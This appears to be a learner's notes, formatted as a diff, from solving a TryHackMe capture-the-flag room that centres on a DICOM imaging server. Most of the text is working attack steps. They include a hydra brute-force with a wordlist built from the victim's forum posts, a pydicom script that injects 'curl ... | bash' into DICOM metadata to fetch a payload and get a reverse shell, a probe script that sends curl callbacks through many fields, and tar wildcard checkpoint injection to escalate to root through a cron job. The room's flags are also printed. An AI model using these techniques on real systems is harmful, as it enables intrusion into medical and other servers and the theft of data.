@@ -1,0 +1,302 @@
+https://tryhackme.com/room/sq3-doctors-orders-4dtbmvsp
+
+Machine IP: 10.144.135.168
+Attack Machine: Kali VM on host machine with OpenVPN profile
+
+# commands
+## comments
+------------------------------------------------------------------------------------------------
+## NOTE: This was the first time working with DICOM so most of my gained knowledge was through AI and other walkthrough assistance ##
+
+# nmap -A -T5 10.144.135.168
+
+## PORT     STATE SERVICE VERSION
+## 22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.5 (Ubuntu Linux; protocol 2.0)
+## | ssh-hostkey: 
+## |   256 2a:53:a3:ba:8c:c1:12:34:83:15:be:e3:aa:78:f0:a0 (ECDSA)
+## |_  256 81:df:46:9c:fc:d2:3b:25:e5:0a:df:42:6d:3e:f5:cc (ED25519)
+## 8080/tcp open  http    Gunicorn
+## |_http-title: The CypherCreek Cyberspace
+## |_http-server-header: gunicorn
+
+Q: What is the AE title?
+A: CCPACS7QK2XM4RT9
+
+## Alright, this one took a lot of trial and error, will walk through my thought process and what ended up working.
+## Walking through the website, I looked through the forums and found the most likely one to give us results.
+## http://10.144.135.168:8080/towncryer/thread/7
+## It's a conversation about password managers, and there was one person who seemed annoyed about their existence, aka, our probable target.
+
+## Guy named: RidgeRunner_84:
+##   Managers? No thanks. I've used the same login for years and it's served me fine everywhere I go. If you can't remember your own password 
+##   that's your problem, not mine. Never written down, never forgotten.
+
+## Guy named F1r3wall_Phil:
+##   Mate, that attitude is exactly how people get done over. Did a little demo at the last Tech Corner meetup — took one member's public posts off 
+##   this very board, ran the whole lot through a scraper into a wordlist, and had their login in about two minutes flat. Folks pick a word they love,
+##   slap a year on the end, and reckon it's a vault. Your own posts are the dictionary someone cracks you with. Get a manager.
+
+## This is our hint, use public posts and smack some years on the end.
+## At first, my thought was to use CeWL for his most used words and then create a wordlist to brute-force one of the login screens.
+
+# cewl -d 3 -m 3 --with-numbers --meta http://10.144.135.168:8080/towncryer/member/RidgeRunner_84 -w cewl.txt
+
+## I then created a rule using hashcat to append the years and some common symbols.
+
+# nano create_sq3_rule.sh
+
+## #!/bin/bash
+## 
+## > sq3.rule
+## echo ":" >> sq3.rule
+## echo "c" >> sq3.rule
+## 
+## symbols=('!' '@' '#' '$' '%' '^' '&' '*' '(' ')' '-' '_' '=' '+' '?' '.')
+## 
+## for x in $(seq 1980 2026); do
+##   n1=${x:0:1}; n2=${x:1:1}; n3=${x:2:1}; n4=${x:3:1}
+## 
+##   echo "\$${n1}\$${n2}\$${n3}\$${n4}" >> sq3.rule
+##   echo "c \$${n1}\$${n2}\$${n3}\$${n4}" >> sq3.rule
+## 
+##   for s in "${symbols[@]}"; do
+##     echo "\$${n1}\$${n2}\$${n3}\$${n4}\$${s}" >> sq3.rule
+##     echo "c \$${n1}\$${n2}\$${n3}\$${n4}\$${s}" >> sq3.rule
+##   done
+## done
+
+# chmod +x create_sq3_rule.sh
+# ./create_sq3_rule.sh
+
+## To save some time, there were way too many words in the wordlist, so I scoured his posts and found some likely candidates.
+## One was his favorite dessert AND the name of his dog: cherrypie
+
+## Since the CeWL output was too large, tried individual names/phrases, and this worked:
+# echo 'cherrypie' > mostlikely.txt
+# hashcat --force -r sq3.rule mostlikely.txt --stdout | sort -u > mostlikelywordlist.txt
+
+## Before running the next command, I inspected the login page for the Town Cryer and got the following info:
+## username = username
+## password = password
+## Error Message = Invalid username or password. Please try again.
+
+# hydra -l RidgeRunner_84 -P mostlikelywordlist.txt 10.144.135.168 -s 8080 \
+#  http-post-form "/towncryer/login:username=^USER^&password=^PASS^:F=Invalid username or password. Please try again." -V -f
+## [8080][http-post-form] host: 10.144.135.168   login: RidgeRunner_84   password: Cherrypie1991
+
+## Logging into his Town Cryer account shows an account task for himself:
+##  Change password on other services - STOP reusing creds!!!
+## So this guy is definitely using this username/password everywhere else.  We should check out Peakbook.
+
+## After logging in and checking messages, we confirm that this Ben Dit (RidgeRunner_84) fellow is the one blackmailing the doctor.
+## Read the messages and look at the screenshot.
+
+Q: What is the user.txt flag?
+A: THM{th1s_institut1on_run5_sh3lls}
+
+## Alright, so the play is to use the screenshot and the dcmtk toolkit, only issue is the screenshot was a bit off.
+## My screenshot says that the host/ip is wrong and the port is also wrong.
+## I ran an nmap scan again on the box but for all port and got the real port.  I also am using the box IP instead of what's shown.
+## Not sure if this is an error or I was expected to do that, but I did that.
+
+## Use the screenshot for the other information.
+# echoscu -v -aet HAYWRD_XR1 -aec CCPACS7QK2XM4RT9 10.144.135.168 11112
+## I: Requesting Association
+## I: Association Accepted (Max Send PDV: 16372)
+## I: Sending Echo Request (MsgID 1)
+## I: Received Echo Response (Success)
+## I: Releasing Association
+
+# findscu -v -S -k QueryRetrieveLevel=STUDY -k PatientName="*" -k StudyInstanceUID -aet HAYWRD_XR1 -aec CCPACS7QK2XM4RT9 10.144.135.168 11112
+## I: Requesting Association
+## I: Association Accepted (Max Send PDV: 16372)
+## I: Sending Find Request (MsgID 1)
+## I: Request Identifiers:
+## I: 
+## I: # Dicom-Data-Set
+## I: # Used TransferSyntax: Little Endian Explicit
+## I: (0008,0052) CS [STUDY]                                  #   6, 1 QueryRetrieveLevel
+## I: (0010,0010) PN [*]                                      #   2, 1 PatientName
+## I: (0020,000d) UI (no value available)                     #   0, 0 StudyInstanceUID
+## I: 
+## E: Find Failed, query keys:
+## E: 
+## E: # Dicom-File-Format
+## E: 
+## E: # Dicom-Meta-Information-Header
+## E: # Used TransferSyntax: Little Endian Explicit
+## E: 
+## E: # Dicom-Data-Set
+## E: # Used TransferSyntax: Little Endian Explicit
+## E: (0008,0052) CS [STUDY ]                                 #   6, 1 QueryRetrieveLevel
+## E: (0010,0010) PN [* ]                                     #   2, 1 PatientName
+## E: (0020,000d) UI (no value available)                     #   0, 0 StudyInstanceUID
+## E: 
+## E: 0006:0317 Peer aborted Association (or never connected)
+## I: Peer Aborted Association
+
+## So no dice on the find, but we might still be able to push files to it and gain a foothold that way.
+
+## We'll create a blank image then convert it to dcm.
+# convert -size 16x16 xc:white blank.jpg
+# img2dcm blank.jpg test.dcm
+# storescu -v -d -aet HAYWRD_XR1 -aec CCPACS7QK2XM4RT9 10.144.135.168 11112 test.dcm
+
+## No dice but got a useful error message:
+##   DIMSE Warning: (HAYWRD_XR1,CCPACS7QK2XM4RT9):
+##   sendMessage: unable to convert dataset from 'JPEG Baseline' transfer syntax to 'Little Endian Explicit'
+
+## Create python script to generate dcm file
+# nano inject.python
+
+# from pydicom.dataset import FileDataset, FileMetaDataset
+# from pydicom.uid import (
+#     SecondaryCaptureImageStorage,
+#     ExplicitVRLittleEndian,
+#     generate_uid
+# )
+# from datetime import datetime
+# 
+# meta = FileMetaDataset()
+# meta.MediaStorageSOPClassUID = SecondaryCaptureImageStorage
+# meta.MediaStorageSOPInstanceUID = generate_uid()
+# meta.TransferSyntaxUID = ExplicitVRLittleEndian
+# meta.ImplementationClassUID = generate_uid()
+# 
+# ds = FileDataset("inj.dcm", {}, file_meta=meta, preamble=b"\0" * 128)
+# 
+# ds.SOPClassUID = SecondaryCaptureImageStorage
+# ds.SOPInstanceUID = meta.MediaStorageSOPInstanceUID
+# ds.PatientName = "Test"
+# ds.PatientID = "12345"
+# ds.Modality = "OT"
+# ds.StudyInstanceUID = generate_uid()
+# ds.SeriesInstanceUID = generate_uid()
+# ds.StudyDate = datetime.now().strftime("%Y%m%d")
+# ds.StudyTime = datetime.now().strftime("%H%M%S")
+# ds.Rows = 1
+# ds.Columns = 1
+# ds.SamplesPerPixel = 1
+# ds.PhotometricInterpretation = "MONOCHROME2"
+# ds.BitsAllocated = 8
+# ds.BitsStored = 8
+# ds.HighBit = 7
+# ds.PixelRepresentation = 0
+# ds.PixelData = b"\x00"
+# ds.InstitutionName = "x;curl -s http://192.168.138.43:8000/c|bash;" #put your own IP here
+# ds.save_as("inj.dcm", enforce_file_format=True)
+
+# python3 inject.py
+# python3 -m http.server 8000 --bind 0.0.0.0
+
+## New terminal
+# nc -lvnp 12345
+
+## New terminal
+# storescu -v -aet HAYWRD_XR1 -aec CCPACS7QK2XM4RT9 10.144.135.168 11112 inj.dcm
+
+Q: What is the root.txt flag?
+A: THM{d4shing_thr0ugh_th3_sh3ll}
+
+-aet HAYWRD_XR1 -aec CCPACS7QK2XM4RT9 10.144.135.168 11112
+
+
+
+
+
+
+## https://dev.to/exploitnotes/sq3-doctors-orders-23go
+## https://www.youtube.com/watch?v=SsJVq4g2Aoc
+## https://drive.google.com/file/d/1Hk4uXq5c_6XXZMlDE3MlmVFuPCS364wm/view
+
+
+# nano probe.py
+#  import pydicom
+#  from pydicom.dataset import FileMetaDataset
+#  from pydicom.uid import generate_uid, SecondaryCaptureImageStorage, ExplicitVRLittleEndian
+#  import numpy as np
+#  
+#  CALLBACK_IP = "192.168.138.43"
+#  PORT = 8000
+#  
+#  fields_to_test = [
+#      "PatientName", "PatientID", "StudyDescription", "SeriesDescription",
+#      "InstitutionName", "ReferringPhysicianName", "AccessionNumber",
+#      "StudyID", "OperatorsName", "PerformingPhysicianName",
+#  ]
+#  
+#  def make_dicom(field_name, payload, filename):
+#      file_meta = FileMetaDataset()
+#      file_meta.MediaStorageSOPClassUID = SecondaryCaptureImageStorage
+#      file_meta.MediaStorageSOPInstanceUID = generate_uid()
+#      file_meta.TransferSyntaxUID = ExplicitVRLittleEndian
+#  
+#      ds = pydicom.dataset.FileDataset(filename, {}, file_meta=file_meta, preamble=b"\0"*128)
+#      ds.Modality = "OT"
+#      ds.StudyInstanceUID = generate_uid()
+#      ds.SeriesInstanceUID = generate_uid()
+#      ds.SOPInstanceUID = file_meta.MediaStorageSOPInstanceUID
+#      ds.SOPClassUID = SecondaryCaptureImageStorage
+#      ds.is_little_endian = True
+#      ds.is_implicit_VR = False
+#      ds.Rows = 8
+#      ds.Columns = 8
+#      ds.SamplesPerPixel = 1
+#      ds.PhotometricInterpretation = "MONOCHROME2"
+#      ds.BitsAllocated = 8
+#      ds.BitsStored = 8
+#      ds.HighBit = 7
+#      ds.PixelRepresentation = 0
+#      ds.PixelData = (np.zeros((8, 8), dtype=np.uint8)).tobytes()
+#  
+#      ds.PatientName = "Test^Patient"
+#      ds.PatientID = "TEST000"
+#  
+#      setattr(ds, field_name, payload)
+#      ds.save_as(filename, write_like_original=False)
+#  
+#  for field in fields_to_test:
+#      payload = f"test; curl http://{CALLBACK_IP}:{PORT}/hit-{field} #"
+#      make_dicom(field, payload, f"./test_{field}.dcm")
+
+# python3 probe.py
+
+# for f in PatientName PatientID StudyDescription SeriesDescription InstitutionName \
+#          ReferringPhysicianName AccessionNumber StudyID OperatorsName PerformingPhysicianName; do
+#   echo "=== Sending field: $f ==="
+#   storescu -aet HAYWRD_XR1 -aec CCPACS7QK2XM4RT9 10.144.135.168 11112 ./test_${f}.dcm
+#   sleep 2
+# done
+
+
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+
+cat /etc/crontab; ls -la /etc/cron.*
+
+orthanc@tryhackme-2404:/etc/cron.d$ cat or
+cat orthanc-backup 
+*/5 * * * * root /opt/cypher-imaging/bin/backup-archive.sh >/dev/null 2>&1
+
+orthanc@tryhackme-2404:/etc/cron.d$ cat /opt/cypher-imaging/bin/backup-archive.sh
+<on.d$ cat /opt/cypher-imaging/bin/backup-archive.sh
+#\!/bin/bash
+cd /var/lib/orthanc/archive && tar czf /var/backups/orthanc-archive.tgz *
+
+printf '%s\n' 'cp /root/root.txt /var/lib/orthanc/archive/root_flag.txt' 'chmod 644 /var/lib/orthanc/archive/root_flag.txt' > exploit.sh
+touch -- '--checkpoint=1'
+touch -- '--checkpoint-action=exec=sh exploit.sh'
+
+OR
+
+cat > shell.sh << 'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootbash
+chmod +s /tmp/rootbash
+EOF
+
+touch "/var/lib/orthanc/archive/--checkpoint=1"
+touch "/var/lib/orthanc/archive/--checkpoint-action=exec=sh shell.sh"
+
+
+
+holy fuck
